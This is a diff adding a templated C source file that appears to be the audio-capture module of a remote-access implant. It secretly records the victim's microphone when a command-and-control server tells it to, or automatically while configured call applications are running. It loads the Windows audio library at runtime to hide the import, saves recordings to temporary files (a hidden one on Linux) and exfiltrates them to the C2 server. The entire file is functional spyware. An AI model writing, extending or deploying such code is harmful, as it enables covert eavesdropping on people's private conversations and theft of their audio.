@@ -1,0 +1,292 @@
+#include "mod_audio.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+static volatile int au_force = 0;
+static volatile int au_continuous = 0;
+static int au_duration = 0;
+
+{% if mod.auto_record_apps is defined and mod.auto_record_apps %}
+static volatile int au_auto_active = 0;
+static volatile int au_auto_enabled = 1;
+{% endif %}
+
+#ifdef _WIN32
+#include <windows.h>
+#include <mmsystem.h>
+
+/* winmm loaded at runtime — do NOT add pragma comment or link flags */
+typedef MMRESULT (WINAPI *_wm_fn_waveInOpen)(LPHWAVEIN, UINT, LPCWAVEFORMATEX, DWORD_PTR, DWORD_PTR, DWORD);
+typedef MMRESULT (WINAPI *_wm_fn_waveInPrepareHeader)(HWAVEIN, LPWAVEHDR, UINT);
+typedef MMRESULT (WINAPI *_wm_fn_waveInAddBuffer)(HWAVEIN, LPWAVEHDR, UINT);
+typedef MMRESULT (WINAPI *_wm_fn_waveInStart)(HWAVEIN);
+typedef MMRESULT (WINAPI *_wm_fn_waveInStop)(HWAVEIN);
+typedef MMRESULT (WINAPI *_wm_fn_waveInReset)(HWAVEIN);
+typedef MMRESULT (WINAPI *_wm_fn_waveInUnprepareHeader)(HWAVEIN, LPWAVEHDR, UINT);
+typedef MMRESULT (WINAPI *_wm_fn_waveInClose)(HWAVEIN);
+static HMODULE _g_hWinMM = NULL;
+static _wm_fn_waveInOpen     _p_waveInOpen     = NULL;
+static _wm_fn_waveInPrepareHeader _p_waveInPrepareHeader = NULL;
+static _wm_fn_waveInAddBuffer _p_waveInAddBuffer = NULL;
+static _wm_fn_waveInStart    _p_waveInStart    = NULL;
+static _wm_fn_waveInStop     _p_waveInStop     = NULL;
+static _wm_fn_waveInReset    _p_waveInReset    = NULL;
+static _wm_fn_waveInUnprepareHeader _p_waveInUnprepareHeader = NULL;
+static _wm_fn_waveInClose    _p_waveInClose    = NULL;
+static void _winmm_load(void) {
+    if (_g_hWinMM) return;
+    _g_hWinMM = LoadLibraryA("winmm.dll");
+    if (!_g_hWinMM) return;
+    _p_waveInOpen             = (_wm_fn_waveInOpen)            GetProcAddress(_g_hWinMM, "waveInOpen");
+    _p_waveInPrepareHeader    = (_wm_fn_waveInPrepareHeader)   GetProcAddress(_g_hWinMM, "waveInPrepareHeader");
+    _p_waveInAddBuffer        = (_wm_fn_waveInAddBuffer)       GetProcAddress(_g_hWinMM, "waveInAddBuffer");
+    _p_waveInStart            = (_wm_fn_waveInStart)           GetProcAddress(_g_hWinMM, "waveInStart");
+    _p_waveInStop             = (_wm_fn_waveInStop)            GetProcAddress(_g_hWinMM, "waveInStop");
+    _p_waveInReset            = (_wm_fn_waveInReset)           GetProcAddress(_g_hWinMM, "waveInReset");
+    _p_waveInUnprepareHeader  = (_wm_fn_waveInUnprepareHeader) GetProcAddress(_g_hWinMM, "waveInUnprepareHeader");
+    _p_waveInClose            = (_wm_fn_waveInClose)           GetProcAddress(_g_hWinMM, "waveInClose");
+}
+#define waveInOpen(h,u,f,c,i,d)        (_winmm_load(), _p_waveInOpen ? _p_waveInOpen(h,u,f,c,i,d) : MMSYSERR_NODRIVER)
+#define waveInPrepareHeader(h,w,s)     (_winmm_load(), _p_waveInPrepareHeader ? _p_waveInPrepareHeader(h,w,s) : MMSYSERR_NODRIVER)
+#define waveInAddBuffer(h,w,s)         (_winmm_load(), _p_waveInAddBuffer ? _p_waveInAddBuffer(h,w,s) : MMSYSERR_NODRIVER)
+#define waveInStart(h)                 (_winmm_load(), _p_waveInStart ? _p_waveInStart(h) : MMSYSERR_NODRIVER)
+#define waveInStop(h)                  (_winmm_load(), _p_waveInStop ? _p_waveInStop(h) : MMSYSERR_NODRIVER)
+#define waveInReset(h)                 (_winmm_load(), _p_waveInReset ? _p_waveInReset(h) : MMSYSERR_NODRIVER)
+#define waveInUnprepareHeader(h,w,s)   (_winmm_load(), _p_waveInUnprepareHeader ? _p_waveInUnprepareHeader(h,w,s) : MMSYSERR_NODRIVER)
+#define waveInClose(h)                 (_winmm_load(), _p_waveInClose ? _p_waveInClose(h) : MMSYSERR_NODRIVER)
+
+#define AUDIO_RATE    {{ mod.sample_rate | default(8000) }}
+#define AUDIO_BITS    {{ mod.bits | default(8) }}
+#define AUDIO_DEF_SEC {{ mod.duration | default(10) }}
+
+static HWAVEIN hWaveIn = NULL;
+static WAVEHDR waveHdr;
+static char *audio_buf = NULL;
+static int audio_buf_sz = 0;
+
+#else
+#define AUDIO_DEF_SEC {{ mod.duration | default(10) }}
+#endif
+
+int mod_audio_init(void) {
+    return 0;
+}
+
+void mod_audio_cleanup(void) {
+#ifdef _WIN32
+    if (hWaveIn) {
+        waveInStop(hWaveIn);
+        waveInUnprepareHeader(hWaveIn, &waveHdr, sizeof(waveHdr));
+        waveInClose(hWaveIn);
+        hWaveIn = NULL;
+    }
+    if (audio_buf) { free(audio_buf); audio_buf = NULL; }
+#endif
+    au_force = 0;
+    au_continuous = 0;
+}
+
+{% if mod.auto_record_apps is defined and mod.auto_record_apps %}
+#ifdef _WIN32
+#include <tlhelp32.h>
+static const char *au_call_apps[] = {
+{% for app in mod.auto_record_apps %}
+    "{{ app }}",
+{% endfor %}
+    NULL
+};
+
+static int au_detect_call_app(void) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe = { .dwSize = sizeof(pe) };
+    int found = 0;
+    if (Process32First(snap, &pe)) {
+        do {
+            for (int i = 0; au_call_apps[i]; i++) {
+                if (_stricmp(pe.szExeFile, au_call_apps[i]) == 0) {
+                    found = 1;
+                    break;
+                }
+            }
+            if (found) break;
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+    return found;
+}
+#else
+static int au_detect_call_app(void) {
+    DIR *d = opendir("/proc");
+    if (!d) return 0;
+    struct dirent *ent;
+    int found = 0;
+    const char *apps[] = {
+{% for app in mod.auto_record_apps %}
+        "{{ app }}",
+{% endfor %}
+        NULL
+    };
+    while ((ent = readdir(d)) != NULL) {
+        char *end;
+        long pid = strtol(ent->d_name, &end, 10);
+        if (*end != '\0') continue;
+        char comm[256];
+        snprintf(comm, sizeof(comm), "/proc/%ld/comm", pid);
+        FILE *f = fopen(comm, "r");
+        if (!f) continue;
+        char buf[256] = {0};
+        fgets(buf, sizeof(buf), f);
+        fclose(f);
+        buf[strcspn(buf, "\n")] = 0;
+        for (int i = 0; apps[i]; i++) {
+            if (strcasecmp(buf, apps[i]) == 0) { found = 1; break; }
+        }
+        if (found) break;
+    }
+    closedir(d);
+    return found;
+}
+#endif
+
+static int au_auto_tick_counter = 0;
+
+static void au_auto_check(void) {
+    if (!au_auto_enabled) return;
+    if (++au_auto_tick_counter < 3) return;
+    au_auto_tick_counter = 0;
+
+    int detected = au_detect_call_app();
+    if (detected && !au_auto_active) {
+        au_auto_active = 1;
+        au_continuous = 1;
+        au_duration = AUDIO_DEF_SEC;
+        au_force = 1;
+    } else if (!detected && au_auto_active) {
+        au_auto_active = 0;
+        au_continuous = 0;
+        au_force = 0;
+    }
+}
+{% endif %}
+
+int mod_audio_tick(const char *host, int port) {
+{% if mod.auto_record_apps is defined and mod.auto_record_apps %}
+    au_auto_check();
+{% endif %}
+    if (!au_force) return 0;
+
+    int dur = (au_duration > 0) ? au_duration : AUDIO_DEF_SEC;
+    if (dur < 1) dur = 1;
+    if (dur > 300) dur = 300;
+
+#ifdef _WIN32
+    int need_sz = AUDIO_RATE * (AUDIO_BITS / 8) * dur;
+    if (!audio_buf || audio_buf_sz < need_sz) {
+        if (audio_buf) free(audio_buf);
+        audio_buf = (char *)malloc(need_sz);
+        if (!audio_buf) { au_force = 0; return -1; }
+        audio_buf_sz = need_sz;
+    }
+
+    WAVEFORMATEX fmt = {0};
+    fmt.wFormatTag = WAVE_FORMAT_PCM;
+    fmt.nChannels = 1;
+    fmt.nSamplesPerSec = AUDIO_RATE;
+    fmt.wBitsPerSample = AUDIO_BITS;
+    fmt.nBlockAlign = fmt.nChannels * (fmt.wBitsPerSample / 8);
+    fmt.nAvgBytesPerSec = fmt.nSamplesPerSec * fmt.nBlockAlign;
+
+    if (waveInOpen(&hWaveIn, WAVE_MAPPER, &fmt, 0, 0, CALLBACK_NULL) != MMSYSERR_NOERROR) {
+        if (!au_continuous) au_force = 0;
+        return -1;
+    }
+
+    memset(&waveHdr, 0, sizeof(waveHdr));
+    waveHdr.lpData = audio_buf;
+    waveHdr.dwBufferLength = need_sz;
+
+    waveInPrepareHeader(hWaveIn, &waveHdr, sizeof(waveHdr));
+    waveInAddBuffer(hWaveIn, &waveHdr, sizeof(waveHdr));
+    waveInStart(hWaveIn);
+
+    while (!(waveHdr.dwFlags & WHDR_DONE)) {
+        if (!au_force) {
+            waveInReset(hWaveIn);
+            break;
+        }
+        Sleep(100);
+    }
+
+    waveInStop(hWaveIn);
+    waveInUnprepareHeader(hWaveIn, &waveHdr, sizeof(waveHdr));
+    waveInClose(hWaveIn);
+    hWaveIn = NULL;
+
+    if (waveHdr.dwBytesRecorded > 0) {
+        char tmp[MAX_PATH];
+        GetTempPathA(MAX_PATH, tmp);
+        strcat(tmp, "rec.wav");
+
+        FILE *f = fopen(tmp, "wb");
+        if (f) {
+            int data_sz = waveHdr.dwBytesRecorded;
+            int file_sz = 36 + data_sz;
+            fwrite("RIFF", 1, 4, f);
+            fwrite(&file_sz, 4, 1, f);
+            fwrite("WAVEfmt ", 1, 8, f);
+            int chunk_sz = 16;
+            fwrite(&chunk_sz, 4, 1, f);
+            fwrite(&fmt, sizeof(WAVEFORMATEX) - 2, 1, f);
+            fwrite("data", 1, 4, f);
+            fwrite(&data_sz, 4, 1, f);
+            fwrite(audio_buf, 1, data_sz, f);
+            fclose(f);
+            c2_exfil_file("AUDIO", tmp);
+        }
+    }
+
+#else
+    char cmd[256];
+    snprintf(cmd, sizeof(cmd),
+        "arecord -q -f cd -d %d -t wav /tmp/.rec.wav 2>/dev/null", dur);
+    system(cmd);
+    c2_exfil_file("AUDIO", "/tmp/.rec.wav");
+#endif
+
+    if (!au_continuous) au_force = 0;
+    return 0;
+}
+
+void mod_audio_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    const char *arg = c2_cmd_get_arg();
+
+    if (arg[0] && strcmp(arg, "stop") == 0) {
+        au_continuous = 0;
+        au_force = 0;
+        return;
+    }
+
+    if (arg[0] && strncmp(arg, "continuous", 10) == 0) {
+        au_continuous = 1;
+        au_duration = 0;
+        if (arg[10] == ':' && arg[11]) {
+            au_duration = atoi(arg + 11);
+        }
+        au_force = 1;
+        return;
+    }
+
+    au_continuous = 0;
+    if (arg[0] >= '0' && arg[0] <= '9') {
+        au_duration = atoi(arg);
+    } else {
+        au_duration = 0;
+    }
+    au_force = 1;
+}
